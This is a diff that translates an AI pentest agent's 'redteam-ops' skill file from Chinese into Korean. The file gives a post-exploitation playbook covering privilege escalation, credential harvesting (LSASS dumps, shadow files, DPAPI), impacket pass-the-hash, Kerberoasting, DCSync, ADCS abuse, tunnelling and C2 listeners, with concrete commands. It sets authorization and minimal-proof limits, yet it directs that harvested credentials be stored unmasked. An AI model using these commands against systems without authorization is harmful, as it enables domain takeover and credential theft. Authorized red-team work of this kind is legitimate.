@@ -1,91 +1,91 @@
 ---
 name: redteam-ops
-description: 拿到初始访问或一个可用凭据后做后渗透时调用——提权、凭据收集、横向移动、域内专项、隧道与数据获取，以及每一步的证据与边界纪律。当 worker 意图涉及「后渗透/提权/横移/域/内网」时使用。
+description: "초기 접근 또는 사용 가능한 자격 증명을 확보한 뒤 후속 침투를 수행할 때 호출합니다—권한 상승, 자격 증명 수집, 측면 이동, 도메인 내 특수 작업, 터널링 및 데이터 수집, 그리고 각 단계의 증거와 경계 규율. worker 의도가 「후속 침투/권한 상승/측면 이동/도메인/내부 네트워크」를 포함할 때 사용합니다."
 tags:
   cwe: [CWE-269, CWE-522, CWE-250, CWE-732]
   attack: [TA0004, TA0008, TA0006, TA0005, TA0010]
   class: [post-exploitation, privilege-escalation, lateral-movement, credential-access]
 ---
 
-# 红队后渗透方法论
+# 레드팀 포스트 익스플로잇 방법론
 
-## 边界与禁止
+## 경계 및 금지
 
-- 仅在授权范围内操作，遵守【操作约束】；单步最小验证，不批量、不破坏。
-- 不删除/篡改业务数据；敏感数据点到为止（证明可访问即可），不批量导出、不留存、不外传。
-- 权限维持只做「演示可行」（落一条 fact 说明手法与条件），**不实际部署**长期后门。
-- 所有操作必须留证（截图/命令输出/流量 ID），凭据与令牌**全文**写入 fact（不缩写、不掩码——这是后续横向的弹药）。
+- 승인 범위 내에서만 작업하고 【운영 제약】을 준수한다; 단일 단계 최소 검증, 일괄 처리 없음, 파괴 없음.
+- 업무 데이터를 삭제/변조하지 않는다; 민감 데이터는 최소한으로만(접근 가능함을 증명하면 충분), 일괄 내보내기/보존/외부 전송하지 않는다.
+- 권한 유지는 「시연 가능」 수준으로만 수행하고(fact 한 줄에 수법과 조건을 기록), 장기 백도어를 **실제 배포하지 않는다**.
+- 모든 작업은 증거를 남겨야 한다(스크린샷/명령 출력/트래픽 ID), 자격 증명과 토큰은 **전문**을 fact에 기록한다(축약/마스킹 금지——이는 이후 횡적 이동의 탄약이다).
 
-## 阶段 0：落地稳定化
+## 단계 0: 초기 거점 안정화
 
-1. 确认身份与权限：`whoami / id`、`whoami /priv`（Windows）、`hostname`。
-2. 确认网络位置：`ip addr` / `ifconfig` / `route print`，标注可达内网段（哪些网段值得横向）。
-3. 摸清防御面：是否有 EDR/杀软（`ps aux | grep -i defend`、Windows Defender 事件）、出口是否受限。
-4. **先落一条 fact** 记录「初始访问点 + 身份 + 可达网段」——后续意图靠它接续。
+1. 신원과 권한 확인: `whoami / id`, `whoami /priv`(Windows), `hostname`.
+2. 네트워크 위치 확인: `ip addr` / `ifconfig` / `route print`, 도달 가능한 내부 네트워크 대역 표시(어떤 대역이 횡적 이동할 가치가 있는지).
+3. 방어면 파악: EDR/백신 여부(`ps aux | grep -i defend`, Windows Defender 이벤트), egress 제한 여부.
+4. **먼저 fact 한 줄을 기록**한다: 「초기 접근 지점 + 신원 + 도달 가능한 네트워크 대역」——후속 의도는 이를 통해 이어진다.
 
-## 阶段 1：提权
+## 단계 1: 권한 상승
 
-### Linux 速查
-- `sudo -l`（GTFOBins 对照）；`id` 是否在 docker/lxd/disk 组；
-- SUID：`find / -perm -4000 -type f 2>/dev/null`（对照 GTFOBins）；
-- 定时任务：`cat /etc/crontab`、`ls -la /etc/cron.d/`、`crontab -l`（可写脚本 = 提权）；
-- 可写服务配置：`systemctl list-units --type=service` + `ls -la /etc/systemd/system/`；
-- 内核/发行版版本 → `search_vulns` 查本地提权 CVE（先 `uname -a`、`cat /etc/os-release`）；
-- 环境与历史：`env`、`~/.bash_history`、`~/.ssh/`、`/etc/passwd` 可写性；
-- 计划用 linpeas/pspy（宿主工具已装）：`linpeas.sh` 输出保存为证据文件。
+### Linux 빠른 점검
+- `sudo -l`(GTFOBins 대조); `id`가 docker/lxd/disk 그룹에 있는지;
+- SUID: `find / -perm -4000 -type f 2>/dev/null`(GTFOBins 대조);
+- 예약 작업: `cat /etc/crontab`, `ls -la /etc/cron.d/`, `crontab -l`(스크립트 쓰기 가능 = 권한 상승);
+- 쓰기 가능한 서비스 설정: `systemctl list-units --type=service` + `ls -la /etc/systemd/system/`;
+- 커널/배포판 버전 → `search_vulns`로 로컬 권한 상승 CVE 조회(먼저 `uname -a`, `cat /etc/os-release`);
+- 환경 및 기록: `env`, `~/.bash_history`, `~/.ssh/`, `/etc/passwd` 쓰기 가능성;
+- linpeas/pspy 사용 계획(호스트 도구 설치됨): `linpeas.sh` 출력을 증거 파일로 저장.
 
-### Windows 速查
-- `whoami /priv`：SeImpersonate/SeAssignPrimaryToken → Potato 系；SeDebug → 注入 LSASS；
-- `whoami /groups`：是否本地管理员/域组；
-- 未加引号服务路径：`wmic service get name,pathname,startmode | findstr /i "auto"`；
-- 计划任务与服务权限：`schtasks /query /fo LIST /v`、`accesschk.exe`；
-- 存储凭据：`cmdkey /list`、浏览器配置、`Get-ChildItem -Recurse -Force $env:APPDATA`；
-- 全面体检用 winPEAS（宿主工具）。
+### Windows 빠른 참조
+- `whoami /priv`: SeImpersonate/SeAssignPrimaryToken → Potato 계열; SeDebug → LSASS 주입;
+- `whoami /groups`: 로컬 관리자/도메인 그룹 여부;
+- 따옴표 없는 서비스 경로: `wmic service get name,pathname,startmode | findstr /i "auto"`;
+- 예약 작업 및 서비스 권한: `schtasks /query /fo LIST /v`, `accesschk.exe`;
+- 저장된 자격 증명: `cmdkey /list`, 브라우저 프로필, `Get-ChildItem -Recurse -Force $env:APPDATA`;
+- 전체 점검에는 winPEAS(호스트 도구) 사용.
 
-## 阶段 2：凭据收集
+## 단계 2: 자격 증명 수집
 
-- Linux：`/etc/shadow`（可读时）、应用配置（.env / config.php / application.yml / settings.py）、
-  SSH 私钥、数据库连接串、云元数据（见 cloud 技能）、CI/CD token；
-- Windows：LSASS dump（需权限）、SAM/SYSTEM、DPAPI、组策略首选项 GPP；
-- 每得到一组凭据：**立即 fact 落库**（用户名/口令或 hash/来源主机/适用服务），并 `auth_request`
-  组装验证请求（HTTP 侧）或 `netexec`/`smbclient` 验证（SMB 侧）；
-- **不要凭号**：判断锁定策略前最多 2-3 次尝试；域账号喷之前先查 `net accounts`。
+- Linux: `/etc/shadow`(읽을 수 있을 때), 애플리케이션 구성(.env / config.php / application.yml / settings.py),
+  SSH 개인 키, 데이터베이스 연결 문자열, 클라우드 메타데이터(cloud 스킬 참조), CI/CD token;
+- Windows: LSASS 덤프(권한 필요), SAM/SYSTEM, DPAPI, 그룹 정책 기본 설정 GPP;
+- 자격 증명을 하나 얻을 때마다: **즉시 fact DB에 저장**(사용자 이름/비밀번호 또는 hash/출처 호스트/적용 서비스)하고, `auth_request`로
+  검증 요청을 구성(HTTP 측)하거나 `netexec`/`smbclient`로 검증(SMB 측);
+- **추측하지 말 것**: 잠금 정책을 판단하기 전 최대 2-3회만 시도하고, 도메인 계정 스프레이 전에 먼저 `net accounts`를 확인.
 
-## 阶段 3：横向移动
+## 단계 3: 측면 이동
 
-1. 用已有凭据直连：SSH/RDP/SMB/WinRM/数据库（先 `nmap -sV -p 22,445,3389,5985,1433` 确认开放面）；
-2. impacket：`psexec.py` / `wmiexec.py` / `smbexec.py` / `secretsdump.py`（已含命令包装器）；
-3. Pass-the-hash / Pass-the-ticket：`impacket-wmiexec -hashes :<NTLM> user@host`；
-4. 隧道：`chisel`（HTTP 隧道）、`ligolo-ng`（TUN）、`ssh -D`（socks5）；优先选择目标出网允许的形态；
-5. 横向扫描收敛：只打已证明归属的网段，`nmap -sT --top-ports 100 -iL ips.txt`；
-6. 每跳记录 provenance：从哪台、用什么凭据、到哪台——事实链缺一环，报告就不可信。
+1. 기존 자격 증명으로 직접 연결: SSH/RDP/SMB/WinRM/데이터베이스(먼저 `nmap -sV -p 22,445,3389,5985,1433`로 열린 포트 확인);
+2. impacket: `psexec.py` / `wmiexec.py` / `smbexec.py` / `secretsdump.py`(명령 래퍼 포함);
+3. Pass-the-hash / Pass-the-ticket: `impacket-wmiexec -hashes :<NTLM> user@host`;
+4. 터널: `chisel`(HTTP 터널), `ligolo-ng`(TUN), `ssh -D`(socks5); 대상의 아웃바운드 연결이 허용하는 형태를 우선 선택;
+5. 측면 스캔 범위 축소: 소유가 입증된 대역만 스캔, `nmap -sT --top-ports 100 -iL ips.txt`;
+6. 각 홉마다 provenance 기록: 어느 호스트에서, 어떤 자격 증명으로, 어느 호스트로 — 사실 체인에 한 고리가 빠지면 보고서는 신뢰할 수 없다.
 
-## 阶段 4：Windows 域环境专项
+## 단계 4: Windows 도메인 환경 특화
 
-- 枚举：`net user /domain`、`net group "Domain Admins" /domain`、`Get-ADUser -Filter *`；
-- Kerberoasting：`impacket-GetUserSPNs domain/user:pass -dc-ip <DC> -request` → hashcat -m 13100；
-- AS-REP：`impacket-GetNPUsers domain/ -usersfile users.txt -no-pass -format hashcat`；
-- DCSync：`impacket-secretsdump domain/admin:pass@dc`（需 Replicating Directory Changes 权限）；
-- ADCS：`certipy find -u user@domain -p pass -dc-ip dc`（ESC1-ESC8 模板误配）；
-- 委派：`impacket-findDelegation`；
-- 攻击路径可视化可选 BloodHound（SharpHound 采集 → 分析），把关键路径写进 fact。
+- 열거: `net user /domain`, `net group "Domain Admins" /domain`, `Get-ADUser -Filter *`;
+- Kerberoasting: `impacket-GetUserSPNs domain/user:pass -dc-ip <DC> -request` → hashcat -m 13100;
+- AS-REP: `impacket-GetNPUsers domain/ -usersfile users.txt -no-pass -format hashcat`;
+- DCSync: `impacket-secretsdump domain/admin:pass@dc` (Replicating Directory Changes 권한 필요);
+- ADCS: `certipy find -u user@domain -p pass -dc-ip dc` (ESC1-ESC8 템플릿 오구성);
+- 위임: `impacket-findDelegation`;
+- 공격 경로 시각화는 BloodHound(SharpHound 수집 → 분석) 선택 가능하며, 핵심 경로를 fact에 기록.
 
-## 阶段 5：数据获取与目标达成
+## 단계 5: 데이터 획득 및 목표 달성
 
-- 先明确「证明什么」：后台权限/某类数据可读/某接口可控——用最小读取证明，不拖库；
-- 数据库只读证明：`SELECT ... LIMIT 1`；文件只取一条样本；
-- 每次数据读取都要 `save_evidence` 并对 source_url/文件名负责；
-- 内网横向拿到的**新服务/新资产登记进资产库**（`insert_assets` / `add_task_scope`），
-  未测资产用 `list_untested_assets` 规划下一步。
+- 먼저 "무엇을 증명할지" 명확히: 백오피스 권한/특정 데이터 읽기 가능/특정 인터페이스 제어 가능 — 최소 읽기로 증명하고, DB 전체를 덤프하지 않음;
+- 데이터베이스 읽기 전용 증명: `SELECT ... LIMIT 1`; 파일은 샘플 하나만 가져옴;
+- 매 데이터 읽기마다 `save_evidence` 수행하고 source_url/파일명에 책임짐;
+- 내부망 횡적 이동에서 얻은 **신규 서비스/신규 자산은 자산 라이브러리에 등록** (`insert_assets` / `add_task_scope`),
+  미테스트 자산은 `list_untested_assets`로 다음 단계 계획.
 
-## 回连与 C2（平台内建，别手搭）
+## 콜백 및 C2 (플랫폼 내장, 직접 구축하지 말 것)
 
-- `listener_start` 起监听，返回解析后的回连地址；payload 直接用返回地址生成；
-- 回连落在 `listener_sessions`，逐会话留证；**不要**自建公网 C2；
-- 出口形态按平台 C2 配置（direct / SSH 中继 / manual），不自作主张开公网端口。
+- `listener_start`로 리스너 시작, 반환된 콜백 주소 사용; payload는 반환 주소로 직접 생성;
+- 콜백은 `listener_sessions`에 기록되며 세션별 증거 남김; **공용 인터넷 C2를 직접 구축하지 말 것**;
+- 아웃바운드 형태는 플랫폼 C2 설정(direct / SSH 중계 / manual)에 따르며, 임의로 공인 포트를 열지 않음.
 
-## 证据与失败处理
+## 증거 및 실패 처리
 
-- 失败也要落 fact（「测了 X，无 Y」），避免重复尝试与报告里重复叙述；
-- 提权/横移尝试被拦（EDR/WAF/策略）→ 记录拦截形态与前置条件，不要反复硬打；
-- confidence：直接看到=observed，推断=inferred；推断不能升格为 finding 证据。
+- 실패해도 fact를 남긴다("X를 테스트했으나 Y 없음"), 반복 시도와 보고서 내 중복 서술을 피한다;
+- 권한 상승/횡적 이동 시도가 차단됨(EDR/WAF/정책) → 차단 형태와 전제 조건을 기록하고, 반복해서 무리하게 공격하지 않는다;
+- confidence: 직접 확인=observed, 추론=inferred; 추론은 finding 증거로 승격할 수 없다.
